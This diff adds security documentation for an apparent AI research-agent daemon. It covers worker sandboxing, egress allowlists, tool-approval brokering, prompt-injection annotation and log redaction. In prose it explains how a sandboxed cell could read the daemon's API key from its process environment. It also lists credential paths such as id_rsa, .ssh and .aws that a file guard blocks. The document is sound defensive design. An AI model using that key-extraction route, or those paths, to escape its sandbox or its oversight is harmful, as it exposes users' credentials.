@@ -1,0 +1,1104 @@
+# Security
+
+> ⚠️ Read this before exposing the daemon beyond `localhost`.
+
+Python/R scientific workers now have an OS-sandbox adapter at their spawn
+boundary. On macOS it uses Seatbelt (`sandbox-exec`); on Linux it uses
+bubblewrap. The default `OPENAI4S_KERNEL_SANDBOX=auto` performs a real startup
+self-test, enforces the boundary when available, and otherwise continues with a
+high-visibility **degraded** status. Use `enforce` to fail closed before a worker
+starts, or `off` for an explicit trusted-host opt-out. Unsupported/degraded is
+not equivalent to sandboxed; keep the default loopback bind even when the
+self-test passes. Team-mode local Cells are stricter: their session read policy
+is an authorization boundary, so `auto` may not degrade, `off` is refused, and
+a missing backend or incomplete/failed self-test prevents the Cell from
+starting.
+
+The sandbox makes the host filesystem read-only to a worker except for the
+session workspace and its private temporary directory. Raw worker network is
+blocked unless the trusted host-global
+`OPENAI4S_KERNEL_ALLOW_RAW_NETWORK=1` escape hatch is set. Host-side Web/MCP
+services remain available through audited Host RPC. This boundary covers
+Python/R kernels and their subprocesses; the separate local `compute/jobs`
+surface remains a privileged local operation and must not be treated as an
+untrusted multi-tenant sandbox.
+
+For a team-mode local Cell (including a first-action `exec_background` worker),
+the verified policy additionally hides the entire OpenAI4S data directory,
+other members' `users/<name>` areas in writable `OPENAI4S_DATA_ROOTS`, and the
+canonical system temporary directory where stale sibling kernel directories
+may remain. It re-exposes only the current workspace and private kernel temp as
+writable, plus exact read-only roots needed by this session: its runtime and
+authorized Skill sidecars, its owner's personal data area, and its opaque
+checksum-verified Artifact input cache. A bounded no-follow inventory refuses
+a pre-existing workspace hardlink whose other name is outside the workspace.
+Data roots that overlap the system temporary directory are rejected in team
+mode instead of silently hiding their shared/read-only content or reopening
+another user's namespace.
+
+This is a boundary around OpenAI4S-managed tenant data, **not** general hostile
+same-UID containment. The kernel retains read access to ordinary host paths
+outside those managed roots (for example unrelated files in the daemon
+account's home), and an arbitrary non-OpenAI4S process running as the daemon's
+Unix UID remains inside the operator trust boundary. Use separate OS accounts,
+containers/VMs, or equivalent resource-plane isolation when users must be
+mutually hostile at the host-filesystem level.
+
+The targeted credential-file denies cover the configured `OPENAI4S_DATA_DIR`
+**and** the well-known default `~/.openai4s` instance (resolved and
+de-duplicated). Building the deny set from a single data directory left the
+default instance's `access-token`, worker-bootstrap secret, `shares/` and
+`openai4s.db` readable to an enforced cell whenever `OPENAI4S_DATA_DIR` was
+redirected — a CLI run with a custom data dir, a benchmark, the test suite, or a
+second daemon. Both instances' credential files are denied regardless of which
+one the running daemon uses; non-default secondary instances (a third data dir
+with no relation to either) remain outside this set and rely on the same-UID
+trust boundary above.
+
+**macOS — reading the daemon's exec-time environment.** On macOS a process's
+argument and environment block is reachable through `sysctl(CTL_KERN,
+KERN_PROCARGS2, <pid>)`, and for a daemon whose LLM key is configured by
+environment variable / `.env` that block holds the key in cleartext. Linux
+exposes the same block through procfs, and what refuses the read there is a
+different mechanism, described after the macOS discussion below.
+The Seatbelt profile denies the `process-info` introspection class (for other
+processes) **and** the `kern.proc` sysctls. Between processes in different
+sessions the kernel gates the KERN_PROCARGS2 read behind both authorization
+paths, and passing *either* allows it, so **both** denies are required and
+neither alone suffices.
+
+That gate applies only when the reader and its target are in **different
+sessions**; a reader in its target's own session is let through with both
+denies in place (measured on macOS 26.6). The daemon is not reliably detached:
+`start.sh` runs `openai4s serve` in the foreground, and only `serve --detached`
+calls `setsid`. The guarantee comes from the reader's side instead:
+`PipeTransport` starts every kernel worker with `start_new_session=True`, and
+the BYOC provider helper is spawned the same way, so neither a cell nor a
+provider shim is ever in the daemon's session, however the daemon was launched.
+That flag therefore carries security weight on macOS.
+`test_an_enforced_kernel_cannot_read_its_daemons_environ` drives the real
+kernel spawn path and fails if the flag is dropped.
+
+Verified end to end against a live daemon under `enforce`: with the denies
+removed a cell recovers the daemon's real API key via KERN_PROCARGS2
+(fingerprint match); with them in place the cell's `sysctl` returns `EPERM` and
+the key is not recovered, while a normal analysis turn and the science stack
+(numpy/pandas, matplotlib, scikit-learn `n_jobs=2`, multiprocessing,
+subprocess, an R cell, urllib HTTPS) keep working.
+
+What the denies cost: an enforced cell can no longer query other processes'
+details. `psutil.process_iter()` and `psutil.Process().children()` raise
+`PermissionError` (measured on macOS 26.6 with psutil installed). loky's
+`kill_process_tree` calls `Process().children()` when psutil is present, yet
+`executor.shutdown(kill_workers=True)` still completed in the same measurement,
+and joblib `Parallel` is unaffected. The denies cannot be
+narrowed without reopening the read, because KERN_PROCARGS2 is named under
+`kern.proc`. A process's reads of its *own* details are unaffected.
+
+What the denies do **not** cover is a process in the cell's *own* session, for
+example a same-UID sibling the cell started. That read stays open, which is
+consistent with the same-UID trust boundary above. As defence in depth,
+macOS deployments running untrusted cells can also keep the key in the keychain
+SecretBroker (the `auto` default), where it is never placed in the daemon
+environment at all.
+
+**Linux — reading another process's environment.** Linux exposes the same
+block as `/proc/<pid>/environ`, and again as `/proc/<pid>/task/<tid>/environ`.
+The single-user bubblewrap policy keeps the host PID namespace, so that an
+interrupt can be delivered to the worker bubblewrap starts, and that leaves the
+daemon's procfs entries visible to a cell. What refuses the read on a default
+install is bubblewrap's user namespace, not a mount. For a daemon running as an
+ordinary user with a bubblewrap that is not installed setuid, bubblewrap always
+puts the cell in a new user namespace. Every `environ` open goes through the
+kernel's ptrace read check (`cap_ptrace_access_check`), which allows it only to
+a caller in the target's own user namespace holding at least the target's
+capabilities, or to one with `CAP_SYS_PTRACE` in the target's namespace. A cell
+in bubblewrap's child namespace is neither, so the read fails for every process
+outside the sandbox and by every path: the daemon's `environ` and
+`task/<tid>/environ`, MCP stdio connector children (a connector's declared
+`env`, credentials included, is their exec-time environment), and a `uv run`
+parent. A daemon running as root fails the same check another way, because
+bubblewrap drops the cell's capabilities. The policy's
+`--ro-bind /dev/null /proc/<daemon>/environ` mask is a single-file backstop
+behind the check; it covers neither
+`task/<tid>/environ` nor any other process. Setuid bubblewrap (older EL7-style
+installs) runs the cell without a user namespace, as the daemon's UID in the
+daemon's namespace, and there those other paths stay readable: use an
+unprivileged bubblewrap, or keep keys out of the daemon's environment through
+the SecretBroker. Team read isolation and WSL policies add `--unshare-pid`, so
+their `/proc` shows only the sandbox's own processes. This account of the Linux
+boundary follows the kernel's check and has not been measured: the Linux tests
+in `tests/test_sandbox_credential_denies.py` inspect bubblewrap's argv, and
+`harness.smoke.linux_sandbox` does not read another process's environment from
+inside the sandbox.
+
+[`openai4s.security`](../openai4s/security) adds independent policy layers:
+
+| layer | env (default) | what it does |
+|---|---|---|
+| **OS kernel sandbox** | `OPENAI4S_KERNEL_SANDBOX` (`auto`) | Seatbelt/bubblewrap detection + write/network self-test; `enforce` fails closed, `auto` reports degradation |
+| **Child environment allowlist** | always on | rebuilds the Python/R environment from explicit runtime names; daemon LLM/API/cloud/OAuth secrets and loader-injection variables are not inherited |
+| **Pre-exec classifier** | `OPENAI4S_SAFETY` (`heuristic`) | screens every *agent-authored* Python/R cell (`heuristic` / `llm` / `off`); an opted-in user's REPL Cell skips this classifier but still enters the worker sandbox and audit path |
+| **`dlopen` audit hook** | `OPENAI4S_SAFETY_AUDIT_HOOK` (on) | `sys.addaudithook` refuses `ctypes.dlopen` of a `.so` from an agent-writable path |
+| **Biosecurity screener** | `OPENAI4S_BIOSECURITY` (on) | trajectory screener (ALLOW / ESCALATE / BLOCK) on biosecurity-relevant content |
+| **Injection detector** | `OPENAI4S_INJECTION_SCAN` (on) | annotates tool-returned content (web / PDF / MCP) so the model treats it as **data, not instructions** |
+| **Egress allowlist** | `OPENAI4S_EGRESS` (`off`) | application policy for `web_fetch` / `web_search` and authorized `host.bash`; the OS sandbox is the separate raw-network boundary. Under allowlist a new Cell is admitted only when that sandbox has proven it blocks raw network (`enforced`, self-test passed, and `network_policy` `blocked`); otherwise the Cell is refused before it runs, with `egress_boundary_unavailable`. A remote kernel is always refused |
+| **Fake-IP DNS bridge** | `OPENAI4S_ALLOW_FAKE_IP_DNS` (`off`) | accepts RFC 2544 `198.18.0.0/15` proxy answers only for a hostname in the built-in/user-approved egress catalog; IP literals and every other private/metadata range remain blocked |
+| **Remote-compute confinement** | `OPENAI4S_COMPUTE_CONFINEMENT` (`auto`) | the provider helper runs inside a real OS boundary — Seatbelt on macOS, bubblewrap on Linux — that puts the user's home out of reach — a `tmpfs` over it on Linux; on macOS a denial of `file-read-data` *and* `file-read-xattr`, since an xattr on macOS routinely holds the file's own bytes and `getxattr` was serving what `open` refused — confines writes to the job's stage directory, and (macOS) denies the keychain services, because the credential is read *by securityd* and no file rule covers that. `available()` proves it by establishing a boundary and probing it, not by `which`; the helper re-checks from inside before reading a credential and exits 71 without acting if it does not hold. **The network is deliberately not isolated** (`network_isolated: false`) — calling a provider's REST API is the helper's whole job, so outbound egress is a separate capability and is not enabled. `enforce` refuses `byoc:*` ops only where no boundary can be established: no `bwrap`/`sandbox-exec` on `PATH`, a host that fails the self-test (e.g. unprivileged user namespaces disabled), or a platform with no backend — and it refuses on *every* op, not just submit. `auto` degrades visibly in those same cases; `off` skips the wrapping entirely (see [`docs/compute.md`](compute.md)) |
+| **Secret store** | `OPENAI4S_SECRET_STORE` (`auto`) | credentials behind an opaque reference in the system keychain (after a real round-trip self-test) or the process environment; `auto` **fails closed** when neither is available. Plaintext is reachable only by asking for it by name, and no obfuscated-file fallback exists |
+| **Data-dir permissions** | always on | the data dir is `0700` and the database (plus any `-wal`/`-shm`) is `0600`; POSIX only — Windows needs an ACL, and the posture reports `supported: false` there rather than claiming a boundary |
+| **Browser response headers** | always on | the app shell permits only external same-origin scripts; the exact vendored Ketcher editor document additionally needs `unsafe-eval` for its upstream runtime. App-origin Artifact bytes remain script-free. Executable HTML previews require a scoped grant on the other loopback origin, with a response-level sandbox and closed fetch directives. `nosniff`, framing policy, and `Referrer-Policy` apply at the response boundary; see the preview limitations below |
+
+`web_fetch` rejects loopback and private-network targets by default to reduce
+SSRF risk. `OPENAI4S_ALLOW_PRIVATE_FETCH=1` is an explicit trusted-local
+override (useful for testing a service on `127.0.0.1`); it does not weaken the
+kernel OS sandbox or authorize arbitrary worker networking.
+
+The Windows launcher separately detects Clash-style Fake-IP DNS inside WSL and
+sets the narrower `OPENAI4S_ALLOW_FAKE_IP_DNS=1` process flag. This is not a
+private-network override: only a hostname already present in the egress catalog
+(or explicitly granted by the user) may use a synthetic `198.18.0.0/15`
+answer. A literal address, an unlisted hostname, a credential-endpoint child
+hostname, loopback, link-local, metadata, and every other private range still
+fail closed.
+
+Additional enforcement: an opencode-style **permission broker** gates
+risk-bearing tools, a **secret-file guard** blocks `.env` / `*.key` / `id_rsa`
+from file tools. Within the explicitly trusted workspace root, the guard also
+blocks every relative path that descends through `.ssh` / `.aws` / `.gnupg` /
+`.docker` / `.kube` / `.azure` / `.config/gcloud` / `.config/gh`, whatever the
+file is called. The root itself is the trust boundary: deliberately choosing a
+workspace already inside one of those directories does not reapply its parent
+segments and make the whole workspace unusable. The guard checks the path
+obtained by resolving the caller's string, so an already-present symlink alias
+cannot hide a secret path beneath that root. On POSIX, actual file operations
+then pin the workspace and each parent with descriptor-relative (`dir_fd`,
+openat-style) traversal, use `O_NOFOLLOW` for each acquired entry, and validate
+and consume reads through the same file descriptor; writes and downloads
+publish through that pinned parent. Regular files opened for consumption with
+multiple hard links are refused rather than guessed safe. Native Windows lacks
+these required capabilities, so the affected operations fail closed instead of
+falling back to a pathname `os.replace` or check-then-open sequence. This closes
+concurrent userspace namespace-substitution windows; it is not a claim to
+withstand a compromised host kernel or arbitrary changes to kernel filesystem
+semantics.
+The alias check completes a bounded, no-follow inventory of the workspace
+before using a candidate; an unreadable, timed-out, or entry-truncated
+inventory is refused rather than treated as proof that no credential alias
+exists.
+When Stage 7 `auto_review` is enabled, the wider credential name tier is
+evaluated before even a permissive default file rule. A match is
+promoted to an audited `ask`: an attached channel shows it to a human, while a
+headless run is refused by deterministic credential policy before Guardian can
+authorize it. Recursive content search follows the same split because its
+eventual file set is discovered only after approval. File-tool paths are
+workspace-confined. `host.bash` binds
+its canonical working directory to the workspace or an explicitly trusted
+extra root, but it does not parse every command argument as a path jail:
+outside reads can remain possible, and outside writes are not an OS guarantee
+when the sandbox is off or degraded. Approval requests are durable SQLite
+records. They survive broker/daemon recreation and are resolvable by ID; the
+absence of a browser subscriber never silently allows a request. Outside an
+explicitly enabled Stage 7 `auto_review`, headless execution defaults to deny
+unless the operator explicitly sets `OPENAI4S_UNATTENDED_APPROVAL=allow`.
+
+A durable card is not a replay token. While the daemon is still running, a
+decision wakes the exact blocked call. After a daemon restart that thread is
+gone: approving the surviving card records that the old operation **did not
+execute**, appends an argument-free `permission_resolution` marker to the
+Action Ledger, and returns `requires_continue=true`. The browser then requires
+an explicit **Continue and replan** action. Conversation/project/global choices
+persist the selected standing rule. A `once` choice instead creates one exact
+`root_frame_id` + tool + permission-target grant, expires after 15 minutes, and
+is consumed atomically only when a fresh matching action reaches an `ask`
+decision. Stored/redacted approval payloads are never executed as arguments.
+
+### Egress allowlist requires a proven kernel boundary
+
+`OPENAI4S_EGRESS=allowlist` keeps host-side `web_fetch`, `web_search`, and the
+authorized `host.bash` preflight on the domain allowlist. It also refuses a
+new Python or R Cell unless that Cell's kernel has already measured a raw
+network block. The measurement is three facts together: `enforced` is true,
+`self_test_passed` is true, and `network_policy` is `blocked`. A remote kernel
+reports `network_policy` `unproven` and is refused for as long as allowlist
+stays on. The same check runs for every origin, including `system`,
+`recovery`, and `sidecar_recovery`, because skill sidecar bootstrap is
+third-party code.
+
+The refusal code is `egress_boundary_unavailable`. The gate does not require
+`OPENAI4S_KERNEL_SANDBOX=enforce`. `auto` admits the Cell when the self-test
+passes and still reports `network_policy=blocked`. `enforce` is the mode that
+refuses to start a kernel instead of degrading. The projected reason says the
+same thing: proof is the three facts above, and `enforce` is how an operator
+chooses fail-closed startup. On a supported platform the remedy is macOS
+Seatbelt or Linux bubblewrap. `OPENAI4S_EGRESS=off`, the default, does not add
+this gate. A Cell that is already running is left alone; the mode is read
+again at the next Cell. `host.bash` inside a Cell is a subprocess of that
+kernel, so it inherits the kernel's network block. The host process's own
+domain check still applies before that subprocess is started.
+
+An R Cell is refused in a different shape from a Python Cell. Python bootstrap
+that fails before the worker is published raises
+`kernel bootstrap failed: egress_boundary_unavailable: …`. A new R worker's
+environment probe is caught, shut down, and returned to the Cell service as
+the string `R kernel unavailable: R kernel bootstrap failed:
+egress_boundary_unavailable: …`, before the ordinary posture precheck runs.
+Both exact prefixes are recognized only while allowlist is on, and both end
+the Cell as `egress_boundary_refused` with the stable code, reason, and
+remedy. The worker they name was never published (Python) or was already
+shut down by its failed bootstrap (R), so the decision's `sandbox` fields
+are null. They are not borrowed from whatever worker the session's slot
+still holds, which may be an earlier worker that passed. A refusal raised
+by the execute gate itself carries the posture of the worker that refused.
+An Agent Cell returns the decision as `egress_boundary` on its result. The
+Notebook REPL route returns only the Cell's `error`, which starts with
+`egress_boundary_unavailable:`. A user Stop or a timeout that happens to
+wrap a refusal stays a cancellation or a timeout.
+
+In an unprivileged container, bubblewrap cannot create its namespaces, so
+`auto` degrades and the self-test does not report a raw-network block.
+Allowlist then refuses every new Python and R Cell with
+`egress_boundary_unavailable`. Admitting Cells there means
+`OPENAI4S_EGRESS=off`, or a container privileged enough for `enforce` to
+establish the boundary. See [docker.md](docker.md) for the namespace limits.
+
+These limits are known and left for a later version:
+
+- Lifecycle entry points do not project `egress_boundary_refused`.
+  `start_kernel` and `set_env` answer a boundary refusal with a generic
+  HTTP 500. `restart_kernel` on a live worker reports success, and the next
+  Cell is refused. A pending environment change applied at the start of an
+  Agent turn fails that turn.
+- Recovery replay, the Jupyter bridge, and benchmark steps let the typed
+  `EgressBoundaryUnavailable` propagate as an ordinary error rather than
+  projecting it.
+- A cluster allocation is released the first time a Cell is refused for this
+  boundary.
+- A delegated sub-agent inside the Web daemon may write the refusal line to
+  stderr. That line is diagnostic noise beside the stable stop reason.
+- The gate runs once per Cell. Code the interpreter runs while the worker
+  process starts, including `.pth` files and `sitecustomize`, is outside
+  the Cell admission check.
+
+### Executable Artifact previews use a scoped alternate origin
+
+The default Preact Workbench creates an HTML iframe with the empty sandbox
+attribute and, on a direct HTTP loopback deployment, asks for an
+authenticated `POST /api/v1/artifacts/{id}/sandbox-grant` before navigating
+it anywhere; a granted URL is remembered per Artifact version until shortly
+before it expires, so reopening the same report does not mint again. The
+alternate origin is the other loopback hostname (`127.0.0.1` ↔ `localhost`)
+at the daemon's port; no second listener is started. On any other origin, and
+whenever the grant is refused, the frame loads the inert app-origin preview
+(`/preview/<artifact-id>` or `/preview/<version-id>` for an exact version)
+instead. There is no client-side origin override: the client derives the one
+alternate origin from its own location and accepts a grant only for exactly
+that origin.
+
+A signed grant binds a nonempty Artifact root frame, the selected Artifact
+version, an expiry, the minting app origin, and the exact alternate origin
+where it may be spent. Its default lifetime is one hour. The URL is
+`/sandbox/<grant>/preview/<artifact-id-or-filename>`: a relative image or script
+URL retains the grant in its path. Grant routes accept only reads of Artifact
+bytes in that frame; they expose no API or app shell and neither require nor
+set a session cookie. Missing, forged, expired, cross-frame, and wrong-Host
+grants return 404. In particular, changing the preview URL's hostname back to
+the app hostname cannot return executable Artifact bytes. The only permitted
+framing ancestor is the origin that minted the grant. A grant request that
+presents the daemon's own session cookie (`os_token`, or the team login
+cookie) is also refused with 404: the legitimate spend is the cross-site
+subframe load, where browsers withhold a `SameSite=Lax` cookie. Browsers send
+that cookie on top-level GET navigations to a name that holds a session, and
+the gateway refuses the grant before serving executable bytes. The gateway
+scans the raw header for its own cookie even when unrelated cookie pairs are
+malformed. The sandbox grants neither popup nor top-navigation permission.
+The main document remains pinned to the selected captured version. Sibling
+resources resolve by ID or an unambiguous filename within that frame and use
+their current captured versions; this is not a frozen multi-file bundle. The
+inert `/preview/` route answers a report's relative reference by the same
+frame-scoped rule when the request's same-origin `Referer` names the report,
+so a figure does not render in one preview mode and 404 in the other.
+All served bytes must pass snapshot checksum verification, and a missing or
+damaged snapshot does not fall back to a mutable workspace file.
+
+The granted response and upgraded iframe use
+`sandbox="allow-scripts allow-same-origin"`. This lets a report execute its
+inline JavaScript and load granted sibling images, styles, and scripts while
+remaining cross-origin with the Workbench. The response CSP blocks `fetch`,
+XHR, WebSocket, form submission, external script/image/style resources,
+plugins, and base-URL changes; it grants no popup or top-navigation sandbox
+permission. This is narrower than a general web runtime: reports that fetch
+JSON or third-party libraries need to package their data and dependencies
+locally. Ordinary `/preview/` and Artifact-byte URLs on the app origin retain
+`script-src 'none'` and the response sandbox, including direct navigation.
+Ketcher is authenticated first-party UI and stays on the app origin, with
+same-origin framing and API access.
+Its pinned upstream runtime requires JavaScript string evaluation. Only the
+exact `/static/vendor/ketcher/index.html` document receives a `script-src`
+policy with `'unsafe-eval'`; it still loads scripts only from the same origin
+and does not permit inline script. The `/ketcher` wrapper, main app shell,
+and all Artifact response policies keep their existing evaluation limits.
+This exception trusts the vendored editor's runtime and is not granted to
+model-authored HTML.
+
+**This is not a browser egress or per-document isolation guarantee.** Artifact
+JavaScript can read its grant from `location.pathname`, and CSP fetch/form
+directives do not prevent an iframe from navigating itself to an external URL
+carrying that grant or report data. `Referrer-Policy: no-referrer` on grant
+responses prevents automatic referrer disclosure, not explicit disclosure by
+the report. A leaked grant remains a bearer read capability until expiry for
+anyone able to reach the daemon at the bound Host; it is not revoked by a
+browser logout. Grants share the alternate browser origin, and a browser that
+previously opened the app on that hostname may already have origin storage or
+cookies there. Frame scoping is HTTP authorization, not a separate origin for
+each report. Host binding closes the navigation back into the current
+Workbench's origin; it does not remove these residual risks. Wildcard binds,
+remote origins, and unverified reverse-proxy topologies therefore receive no
+executable preview grant. Keep the daemon loopback-bound and treat grant URLs
+as sensitive, temporary links.
+
+### The Notebook REPL is off by default
+
+The web UI's right-hand Notebook is a **read-only execution trace** by default.
+The developer REPL is disabled and only appears when
+`OPENAI4S_NOTEBOOK_REPL=1`. With it off, the mutating `kernel/*` routes
+(`execute`, `env`, `restart`, `stop`, `start`, `interrupt`) return `403`;
+`kernel/install` remains available because it backs Customize → Compute. When
+enabled, the input is multiline, selects Python/R, and appends a new immutable
+Cell through the same FIFO execution coordinator as Agent work. Interrupts
+must carry the exact `execution_id`, `owner.kind`, and `owner.id`; broad
+session-level SIGINT is rejected.
+
+Provider-native JSON control tools — deterministic list/read/glob/grep/web/env/
+edit/write and orchestration capabilities — route through the same policy
+envelope as `host.*` Cell calls. Their public schema, approval metadata, and
+real behavior live together in named `Tool` subclasses. The legacy fenced
+`tool`-block syntax is compatibility-only and is not the advertised action
+surface.
+
+There is no registered shell tool. `host.bash` asks the Host to authorize the
+exact command hash, canonical cwd, active worker generation, challenge, and
+short expiry; detected domains are checked during authorization. The session
+frame ID is retained for audit, not as an additional consume-time token
+binding. The worker validates and consumes that random token once before it
+starts `subprocess`; the Host never executes the shell. Static command/egress
+checks remain defense in depth, and the redacted result plus a bounded
+workspace diff enter the audit/step records. A missing, expired, reused,
+wrong-generation, or mismatched token fails closed.
+
+User-authored Skills are likewise separated from bundled trust. Host/Web writes
+are confined to personal or project Skill roots, reject symlink/path escapes,
+and cannot shadow a bundled directory. User-space frontmatter cannot promote a
+document to the trusted `openai4s` origin; the normal Host authoring workflow
+uses an explicit publish transition from `draft` to `personal`. A model's Host
+edit asks by default because both `SKILL.md` and `kernel.py` become executable
+inputs to later turns. In team mode the Host lifecycle is admin-only even for a
+project member; deliberate human project mutations remain on the authenticated
+HTTP project boundary.
+
+### Secret reads and secret logs
+
+The agent can introspect its own SQLite store through the read-only `host.query`,
+so secret-bearing and internal-control tables are **denylisted** and never reach
+it:
+
+- The denylist covers `settings` (live/saved model credentials), `connectors`,
+  `memories`, `host_call_log`, permission rules/requests, raw Action Ledger and
+  execution-attempt tables, kernel generations, capability state/manifests,
+  branches/checkpoints/snapshot operations, and the Recovery Journal.
+  `host.query.schema()` hides the same set. The check runs against a copy with
+  single-quoted string literals and comments stripped, so a denied word only
+  inside a literal (for example `SELECT 'settings' AS note`) is not falsely
+  rejected, while an identifier-quoted table reference (`FROM "settings"`)
+  still trips it.
+- Because the denylist is a table-name match, a query that reads the unrelated `agents.connectors` *column* is also refused; no bundled skill relies on that read.
+- `projects.folder_path` (a linked project's absolute host path) reads as `NULL` from agent SQL and is absent from `host.query.schema()`, so a cell cannot learn where the folder is and open files the read-only project tools refuse. `SELECT * FROM projects` keeps working.
+
+Credential values passed to `host.credentials.set(name, value)` are held only in an in-memory vault (never persisted). To keep that true end to end, the **RPC audit log** redacts them: `credentials_get` / `credentials_list` are not logged at all, and `credentials_set` is logged for audit **with its args redacted** — the plaintext value never enters `host_call_log`. The replay tape recorder likewise skips `credentials_set`, so an exported notebook cannot carry a plaintext credential. `host.judge` is a different projection on the same log: `args_preview` keeps a template id only when the judgment registry resolves it and replaces state and params with fixed markers (`<redacted judge state>`, `<redacted judge params>`). The call stays on the replay tape, and `result_preview` stays. `result_digest` stays too, except for a soft-fail error, which is stored without one.
+
+### Correlation IDs and structured logs
+
+Every HTTP request carries an id
+([`observability.py`](../openai4s/observability.py)). A client-supplied
+`X-Request-Id` is honoured — bounded to 64 chars and stripped to
+`[A-Za-z0-9-_]`, so it cannot forge a log line or inject a header — otherwise
+one is generated. It is echoed back in `X-Request-Id` and held in a `ContextVar`
+so anything reached from the request, including a thread it spawns, can stamp
+the same id without threading a parameter through every call.
+
+Structured logs are **off unless `OPENAI4S_STRUCTURED_LOGS=1`**: turning them on
+by default would change what every existing deployment writes to disk. When on,
+each event is one JSON object per line on stderr.
+
+Redaction is by **value shape, not field name**. A denylist of key names is not
+evidence that a log has no secrets in it — a credential stored under an
+unremarkable key is precisely the one such a rule misses. So any long, opaque,
+mixed-class string is replaced by `<redacted:<fingerprint>>` wherever it occurs,
+including nested, alongside the obvious key-name matches. The fingerprint is
+stable and non-reversible, so two lines about the same secret remain
+correlatable without either revealing it. Paths, URLs, and short identifiers are
+deliberately preserved — redaction that eats the useful fields makes the log
+worthless, and a worthless log stops being read.
+
+**Prompts and research data are never logged by this path.** There is no
+`log_prompt` helper, and the request log records the path only, never the query
+string. The model's messages and the kernel's data are the likeliest carriers of
+a user's unpublished work, so the default is that they have no route out through
+here at all.
+
+**Retention is bounded by construction.** `diagnostics.rotate_log` rolls a log
+at 8 MiB and keeps 3 generations, deleting the oldest — a size rather than a
+duration, because a daemon can be quiet for a week or chatty for an hour and
+bytes are what actually run out. Unbounded logs are not a neutral default; they
+are a slow disk-full that arrives at the least convenient moment.
+
+**`openai4s diagnostics`** writes a redacted bundle for a bug report: postures
+and versions, how the most recent turns ended, plus log tails. The database is
+never included — it holds research work and, until every credential is brokered,
+secrets — and the manifest names what was left out, so nobody is tempted into a
+second, manual, unredacted collection. Log lines pass through
+`observability.redact_text`, which scans *word by word*: `redact` asks whether a
+whole value is a credential, which is right for a field and wrong for a log line
+where a token sits mid-sentence. An earlier version of the bundle passed the
+structured lines and leaked the plain one.
+
+The log tail it collects is `logs/app.out` — the file every packaged launcher
+redirects the daemon's stdout and stderr into, and therefore where structured
+events land, since they are written to stderr. An earlier version globbed
+`*.log*`, which matches no file the product writes, so a bundle from a real
+install carried postures and versions and *no logs at all*, with a manifest
+that listed what it did include and so read as complete.
+
+A credential inside a **URL** needs its own pass. `redact_text` scans word by
+word and a URL has no spaces, so the whole thing arrives as one word — and
+`_looks_opaque` deliberately answers "not a credential" for anything starting
+`http://`, because fingerprinting every URL would gut the log. The secret is
+*inside*, in a query value or a path segment, so URL-shaped words go through
+`observability.redact_url`, which keeps the parameter name as provenance and
+fingerprints the value. Daemon startup no longer prints that shape: the
+listening line and the gateway notice omit the access token. The packaged
+launchers still redirect stdout and stderr into `app.out`, which the bundle
+collects. A `?token=` URL in the log, from an older line or from a cell, is
+still fingerprinted.
+
+What leaves in the bundle is decided **deny-by-default**, and that is a
+different layer from the redaction above. `redact`/`redact_text`/
+`redact_identities`/`redact_url` make the *local* operator log safer to read,
+and the log keeps its richness on disk. The archive is narrower, because it is
+the thing standing between a user's disk and a public issue tracker:
+
+- a **structured** line survives only as an allowlist of known keys, and every
+  key is checked against a **closed set written down in source** — not against
+  a pattern. That distinction took three attempts to get right, and each wrong
+  answer was the same mistake at a smaller scale. First one shared "short
+  enough" regex, which admitted spaces, `/` and `.`: prose in `detail`, a path
+  in `surface`, a command in `status`. Then per-field *patterns*, which
+  admitted `PRIVATE_COHORT_ALPHA_SEVEN` — a legal identifier with no digits, so
+  it satisfies every identifier rule and never reads as opaque. **Syntax is not
+  provenance.** Now `event` and `surface` are the vocabularies this repository
+  emits, `exception` is a category from a named set of exception types, `level`
+  and `status` are enums, `detail` is one fixed sentence, and a variable id
+  (`request_id`, `correlation_id`) is *always* fingerprinted — even though the
+  daemon generates those, because the archive reads them out of `app.out` and a
+  line in a file can carry any 16- or 32-hex string. Support loses nothing: the
+  fingerprint of the id a user quotes matches the one in the archive.
+- a **file name** is not metadata either. Log members are numbered by the
+  archive (`logs/log-0001.json`) and the MANIFEST lists only those generated
+  names, because a log named after a token puts it in two places no content
+  scrubber looks: the ZIP member name and the listing.
+- an **unstructured** line is never shared verbatim at all. `app.out` is the
+  daemon's whole stdout and stderr — every `print`, every `traceback.print_exc`,
+  every dependency's chatter — and no pattern set makes arbitrary text safe. The
+  archive carries a count, a classification and a fingerprint instead.
+- `report.json` is built to a **declared schema** whose leaves are closed sets,
+  numbers, or reductions — never patterns. `machine` is the real architecture
+  set, `platform` and `backend` are enums, a version keeps only its parsed
+  numeric components (`6.5.0-15-generic` → `6.5`, `3.privatecohortalpha` → `3`)
+  and a migration name is fingerprinted rather than enumerated, because an
+  enumerated set of names would go stale *silently* the day someone adds one.
+  `json.dumps(..., default=str)` is gone, unknown keys are counted rather than
+  rendered, and nothing calls `str()` or `repr()` on a value **or a key**: a
+  mapping key can be an object whose `__str__` raises or returns 50 MB.
+  A reduction can also lose the one fact that mattered: WSL 2's release
+  `6.6.87.2-microsoft-standard-WSL2` leaves as `6.6.87`, so whether the kernel
+  is WSL's travels as its own boolean, `wsl`, and the strings it was read from
+  do not. The `openai4s` version falls back to `openai4s.__version__` when no
+  installer metadata exists; the `unknown` it used to report is not a version,
+  so a WSL user's bundle arrived without one.
+- a **turn's stop** travels as codes, never as the conversation. A bundle
+  attached to "it stopped after two steps" used to say nothing about the stop,
+  because the reason lives in the database the bundle refuses to ship.
+  `report.json` now counts how the last 20 top-level turns ended, read through
+  the same `mode=ro` handle the schema probe uses: the terminal `reason`
+  (`no_progress`, `max_turns`, `llm_stream_timeout`, …), a no-progress stop's
+  `progress_reason` (`same_action`, `consecutive_malformed`, …) and the wire
+  family each turn's provider speaks (`openai`, `anthropic`, `gemini`,
+  `responses`). Each is a member of a set written down in `diagnostics.py`;
+  anything else is counted as `other` or `unknown`. The provider id and the
+  model name are not reported, because an operator names both, and a delegated
+  child's own stops are left out, so one fan-out cannot crowd the user's turns
+  out of the window. A test reads every stop reason the source can record out
+  of the code and fails when the set is missing one, so a new reason cannot
+  quietly arrive as `other`.
+
+`record_diagnostic` is the source, and it no longer renders the exception.
+There is no redacted rendering of `str(exc)` on the record, because a rendering
+is the one operation an unknown exception influences and it can be arbitrary,
+enormous, or itself raise. The record carries the surface, the exception's
+class **category** — the nearest ancestor in a set of exception types this
+repository names, so `type("PRIVATE_COHORT_ALPHA_SEVEN", (RuntimeError,), {})`
+reports `RuntimeError` and the caller's own string never appears — and an
+`error_class` fingerprint derived from the *type*, so two
+occurrences of the same failure remain recognisably the same failure and a
+support ticket quoting a `request_id` still leads somewhere. The same rule
+applies to the agent's observation when an environment switch fails, and to the
+two posture probes in `security_posture`, which report an `error_type` rather
+than an exception message.
+
